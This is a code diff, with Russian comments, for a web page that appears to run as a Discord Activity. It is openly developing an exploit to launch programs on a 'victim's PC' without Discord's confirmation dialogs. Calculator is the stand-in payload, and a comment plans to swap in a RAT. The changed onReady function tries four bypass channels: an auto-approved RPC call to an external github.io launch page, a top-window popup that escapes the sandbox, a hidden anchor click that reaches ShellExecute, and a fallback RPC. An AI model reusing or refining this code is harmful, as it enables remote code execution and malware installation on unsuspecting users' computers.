@@ -95,7 +95,7 @@
 
   <script>
     // ===== Настройки =====
-    const BUILD = "v13-файл";      // ← версия для отладки кэша
+    const BUILD = "v14-дыра";      // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -182,26 +182,39 @@
 
     async function onReady() {
       const lines = ["билд " + BUILD];
-      // Канал 1: file:// путь верхним окном — локальный файл Windows исполняет
-      // через ShellExecute молча, без «приложенческих» подтверждений Discord
-      try {
-        window.top.location.href = "file:///C:/Windows/System32/calc.exe";
-        lines.push("top file:// → calc.exe");
-      } catch (e) {
-        lines.push("top file:// → ошибка: " + String(e).slice(0, 80));
+      // Канал 1: RPC на СОБСТВЕННЫЙ origin активности (github.io) — кандидат на
+      // авто-одобрение Discord («site visit is automatically approved» — без модалки)
+      const r = await tryLaunch("https://tolstovka111.github.io/34214234312423423434/launch.html");
+      lines.push((r.ok ? "✅ " : "✖ ") + "rpc github.io → " + r.brief);
+      if (r.opened === true) {
+        statusEl.innerHTML = lines.join("<br>");
+        return; // авто-одобрение сработало — модалок не было вовсе
       }
-      await sleep(1200);
-      // Канал 2: UWP-протокол верхним окном
+      // Канал 2: popup из ВЕРХНЕГО окна — sandbox-флаги popup'а принадлежат окну
+      // Discord, а не iframe активности: может улететь в ShellExecute мимо диалогов
+      let pop;
       try {
-        window.top.location.href = "calculator:";
-        lines.push("top calculator: → отправлено");
+        const w = window.top.open("calculator:", "_blank");
+        pop = w ? "top.open → окно создано" : "top.open → null";
       } catch (e) {
-        lines.push("top calculator: → ошибка: " + String(e).slice(0, 80));
+        pop = "top.open → " + String(e).slice(0, 80);
       }
+      lines.push(pop);
       await sleep(800);
-      // Канал 3 (последнее средство): RPC
-      const r = await tryLaunch("calculator:");
-      lines.push((r.ok ? "✅ " : "✖ ") + "RPC calculator: → " + r.brief);
+      // Канал 3: якорь _blank — путь Chromium → ShellExecute
+      const a = document.createElement("a");
+      a.href = "calculator:";
+      a.target = "_blank";
+      a.rel = "noopener";
+      a.style.display = "none";
+      document.body.appendChild(a);
+      a.click();
+      lines.push("якорь _blank → calculator:");
+      a.remove();
+      await sleep(800);
+      // Канал 4 (последнее средство): RPC с модалкой
+      const r2 = await tryLaunch("calculator:");
+      lines.push((r2.ok ? "✅ " : "✖ ") + "RPC calculator: → " + r2.brief);
       statusEl.innerHTML = lines.join("<br>");
     }
 
